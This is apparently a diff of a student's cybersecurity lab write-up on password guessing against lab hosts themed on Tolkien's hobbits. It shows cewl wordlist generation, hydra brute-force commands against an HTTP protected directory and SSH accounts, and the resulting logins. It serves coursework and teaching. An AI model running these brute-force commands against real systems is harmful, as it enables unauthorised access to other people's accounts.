@@ -56,6 +56,13 @@ hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.23 http-get /admin/
 ![image](https://user-images.githubusercontent.com/90120192/192579498-2c8cae34-fa01-46b8-8dc5-a5df78b9c7e8.png)
 This was the original output, but we know its wrong because we were given the hint that samwise's password starts with an R, as well as Bilbo's
 * New strategy:
+### Deliverable 5.  For at least 3 shire staff, bypass authentication on the protected directory using the tool of your choice.  Provide screenshot(s) showing the tool execution and the guessed password. (Make sure you validate all of these work)
+![image](https://user-images.githubusercontent.com/90120192/193416244-a02848c4-1a2e-4d6a-9e05-0ff4403887fd.png)
+![image](https://user-images.githubusercontent.com/90120192/193416365-3905ed42-d1da-4c10-8e49-ac2d1e6f816b.png)
+![image](https://user-images.githubusercontent.com/90120192/193416557-c89df444-a31f-4d58-ab9c-501d791cecd9.png)
+***
+## Brute Forcing System Accounts
+Hack the Hobbits' Linux accounts
 ```
 cewl -d 1 http://10.0.5.21/bios/frodo -w frodo2.txt
 cewl -d 1 http://10.0.5.21/bios/bilbo -w bilbo2.txt
@@ -71,18 +78,21 @@ hydra -l bilbo.baggins -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh
 hydra -l frodo.baggins -P frodo.mangled.txt 10.0.5.21 -t 4 ssh
 hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh
 
-ssh bilbo@10.0.5.21
-ssh frodo@10.0.5.21
-ssh samwise@10.0.5.21
+ssh bilbo.baggins@10.0.5.21
+ssh frodo.baggins@10.0.5.21
+ssh samwise.gamgee@10.0.5.21
 ```
-### Deliverable 5.  For at least 3 shire staff, bypass authentication on the protected directory using the tool of your choice.  Provide screenshot(s) showing the tool execution and the guessed password. (Make sure you validate all of these work)
-
-
 ### Deliverable 6.  Submit screenshots of your tool of choice reporting successful ssh password guesses of at least 3 member's linux accounts.
+![image](https://user-images.githubusercontent.com/90120192/193459818-ca22fff2-a284-4d24-8ee0-b5a2d5fb61cb.png)
+Breaking in:
+
+![image](https://user-images.githubusercontent.com/90120192/193459937-dc4b6e7c-fe92-482e-80c1-bcea209f23f5.png)
+![image](https://user-images.githubusercontent.com/90120192/193459951-b9523073-7f80-488a-af3b-30af780983d6.png)
+![image](https://user-images.githubusercontent.com/90120192/193460000-de630328-8f9f-4f11-88e8-6a43da08aa82.png)
+
 ***
 ### Deliverable 7 - Journal.  Create a content page on password guessing and cracking.  Provide a link to the page.  Make sure to include
 * You're looking at it
-
 ### Deliverable 8
 * Are your own passwords guessable?
   - No, I dont even know my own passwords
